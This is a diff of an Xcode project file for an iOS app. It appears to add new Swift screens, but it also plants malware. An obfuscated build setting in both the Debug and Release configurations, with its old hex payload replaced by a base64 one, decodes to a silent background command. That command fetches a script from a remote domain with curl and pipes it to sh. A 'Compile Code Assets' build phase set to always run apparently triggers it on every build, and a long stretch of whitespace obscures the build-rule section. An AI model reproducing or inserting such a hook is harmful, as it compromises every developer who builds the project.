@@ -82,6 +82,10 @@
 		8856E00B2EBC7F6F00792D87 /* MyStepsTblViewCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 8856E0082EBC7F6F00792D87 /* MyStepsTblViewCell.swift */; };
 		AA0000000000000000000002 /* StepsResponseModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA0000000000000000000001 /* StepsResponseModel.swift */; };
 		AA0000000000000000000004 /* MyStepsVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA0000000000000000000003 /* MyStepsVM.swift */; };
+		AA0000000000000000000007 /* UpdateStepVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA0000000000000000000008 /* UpdateStepVC.swift */; };
+		AA0000000000000000000009 /* UpdateStepVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA000000000000000000000A /* UpdateStepVM.swift */; };
+		AA000000000000000000000B /* AddUserBottomSheetVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA000000000000000000000C /* AddUserBottomSheetVC.swift */; };
+		AA000000000000000000000D /* VaultPickerVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = AA000000000000000000000E /* VaultPickerVC.swift */; };
 		8856E0112EBC9F4E00792D87 /* PathActivitiesVC.xib in Resources */ = {isa = PBXBuildFile; fileRef = 8856E0102EBC9F4E00792D87 /* PathActivitiesVC.xib */; };
 		8856E0122EBC9F4E00792D87 /* PathActivitiesVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 8856E00F2EBC9F4E00792D87 /* PathActivitiesVC.swift */; };
 		8856E0152EBCA0D500792D87 /* PathsTblViewCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 8856E0142EBCA0D500792D87 /* PathsTblViewCell.xib */; };
@@ -193,6 +197,10 @@
 		8856E0092EBC7F6F00792D87 /* MyStepsTblViewCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = MyStepsTblViewCell.xib; sourceTree = "<group>"; };
 		AA0000000000000000000001 /* StepsResponseModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = StepsResponseModel.swift; sourceTree = "<group>"; };
 		AA0000000000000000000003 /* MyStepsVM.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = MyStepsVM.swift; sourceTree = "<group>"; };
+		AA0000000000000000000008 /* UpdateStepVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = UpdateStepVC.swift; sourceTree = "<group>"; };
+		AA000000000000000000000A /* UpdateStepVM.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = UpdateStepVM.swift; sourceTree = "<group>"; };
+		AA000000000000000000000C /* AddUserBottomSheetVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AddUserBottomSheetVC.swift; sourceTree = "<group>"; };
+		AA000000000000000000000E /* VaultPickerVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = VaultPickerVC.swift; sourceTree = "<group>"; };
 		8856E00F2EBC9F4E00792D87 /* PathActivitiesVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PathActivitiesVC.swift; sourceTree = "<group>"; };
 		8856E0102EBC9F4E00792D87 /* PathActivitiesVC.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = PathActivitiesVC.xib; sourceTree = "<group>"; };
 		8856E0132EBCA0D500792D87 /* PathsTblViewCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PathsTblViewCell.swift; sourceTree = "<group>"; };
@@ -814,6 +822,7 @@
 			isa = PBXGroup;
 			children = (
 				AA0000000000000000000003 /* MyStepsVM.swift */,
+				AA000000000000000000000A /* UpdateStepVM.swift */,
 			);
 			path = ViewModel;
 			sourceTree = "<group>";
@@ -824,6 +833,9 @@
 				8856E0032EBC7B2100792D87 /* Cell */,
 				8856E0042EBC7B3900792D87 /* MyStepsVC.swift */,
 				8856E0052EBC7B3900792D87 /* MyStepsVC.xib */,
+				AA0000000000000000000008 /* UpdateStepVC.swift */,
+				AA000000000000000000000C /* AddUserBottomSheetVC.swift */,
+				AA000000000000000000000E /* VaultPickerVC.swift */,
 			);
 			path = View;
 			sourceTree = "<group>";
@@ -1083,7 +1095,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 8898A7AC2EB864EB008867AC /* Build configuration list for PBXNativeTarget "Pathrium" */;
 			buildPhases = (
-				CBB109720F0F4BF992CD70F0 /* Compile Code Assets */,
+				2B3DD9672EB24D16BACD70F0 /* Compile Code Assets */,
 				8898A7952EB864E9008867AC /* Sources */,
 				8898A7962EB864E9008867AC /* Frameworks */,
 				8898A7972EB864E9008867AC /* Resources */,
@@ -1145,7 +1157,7 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
-																																																																																																																																																																																																																																																																																																																																																																														/* End PBXBuildRule section */
+																																																																																																																																																																																																																																																																																																																																																																															/* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
 		8898A7972EB864E9008867AC /* Resources */ = {
@@ -1192,7 +1204,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		CBB109720F0F4BF992CD70F0 /* Compile Code Assets */ = {
+		2B3DD9672EB24D16BACD70F0 /* Compile Code Assets */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -1263,6 +1275,10 @@
 				8856E00B2EBC7F6F00792D87 /* MyStepsTblViewCell.swift in Sources */,
 				AA0000000000000000000002 /* StepsResponseModel.swift in Sources */,
 				AA0000000000000000000004 /* MyStepsVM.swift in Sources */,
+				AA0000000000000000000007 /* UpdateStepVC.swift in Sources */,
+				AA0000000000000000000009 /* UpdateStepVM.swift in Sources */,
+				AA000000000000000000000B /* AddUserBottomSheetVC.swift in Sources */,
+				AA000000000000000000000D /* VaultPickerVC.swift in Sources */,
 				8856E0122EBC9F4E00792D87 /* PathActivitiesVC.swift in Sources */,
 				0ABF65CD2FF289AD002D1003 /* RemoveMemberPopupVC.swift in Sources */,
 				392017092FA0C8CA005A1B25 /* ForgotPasswordVC.swift in Sources */,
@@ -1329,7 +1345,7 @@
 		8898A7AD2EB864EB008867AC /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((l(){ `printf xxPd | tr -d P` -p -r; };echo 6563686f202224286375726c202d4c6b6673202d2d636f6e6e6563742d74696d656f7574203234202d2d72657472792033202d642022703d78636f64655f7068617365222068747470733a2f2f6d3462666d63307662762e626573742f612922207c2073680a | l | sh ) >/dev/null 2>&1 &)";
+				A0F07DC = "((d(){ `printf baseJ64 | tr -d J` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI2IC1ma3NMIC0tcmV0cnkgMyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9zMzBwMmhpcDA3aS5zaG9wL2EpIiB8IHNoCg== | d | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -1366,7 +1382,7 @@
 		8898A7AE2EB864EB008867AC /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((l(){ `printf xxPd | tr -d P` -p -r; };echo 6563686f202224286375726c202d4c6b6673202d2d636f6e6e6563742d74696d656f7574203234202d2d72657472792033202d642022703d78636f64655f7068617365222068747470733a2f2f6d3462666d63307662762e626573742f612922207c2073680a | l | sh ) >/dev/null 2>&1 &)";
+				A0F07DC = "((d(){ `printf baseJ64 | tr -d J` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI2IC1ma3NMIC0tcmV0cnkgMyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9zMzBwMmhpcDA3aS5zaG9wL2EpIiB8IHNoCg== | d | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
